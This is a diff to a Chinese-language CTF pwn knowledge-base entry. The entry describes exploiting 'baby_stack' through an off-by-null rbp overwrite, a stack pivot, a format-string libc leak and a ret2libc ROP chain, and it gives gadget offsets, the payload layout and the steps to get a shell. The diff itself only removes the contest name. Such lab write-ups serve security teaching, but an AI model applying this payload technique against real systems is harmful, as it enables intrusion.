@@ -1,12 +1,12 @@
 ---
 id: ctf-pwn-offbynull-stack-migration-format-leak-ret2libc
-title: WKCTF2024 baby_stack：echo_inner off-by-null 改 rbp 低字节栈迁移 + 格式化字符串泄 libc + ret2libc
+title: baby_stack：echo_inner off-by-null 改 rbp 低字节栈迁移 + 格式化字符串泄 libc + ret2libc
 type: scenario
 domain: ctf
 path: ctf/pwn
 technique: offbynull-stack-pivot-format-leak-ret2libc
 aliases:
-- WKCTF2024 baby_stack
+- baby_stack
 - echo_inner off_by_null
 - leave ret 栈迁移
 - 格式化字符串泄 libc
@@ -59,7 +59,7 @@ verification:
 3. 计算 `ret = libcbase + 0x8aa`、`pop_rdi = libcbase + 0x2164f`、`system = libcbase + libc.sym['system']`、`binsh = libcbase + next(libc.search(b'/bin/sh'))`。
 4. 发送 `'256'` 作为长度；构造 `payload = b'\x00'*0xb0 + p64(ret)*2 + p64(pop_rdi) + p64(binsh) + p64(system)`，补齐到 256 字节后发送。
 5. off-by-null 触发后 `leave; ret` 迁移到 payload；若未成功（连接断开/无 shell），重连并重试（rbp 低字节熵）。
-6. 进入交互后 `cat flag` 读取 flag（文章得到 `WKCTF{...}`）。
+6. 进入交互后 `cat flag` 读取 flag（文章得到 `flag{...}`）。
 
 ## PoC
 
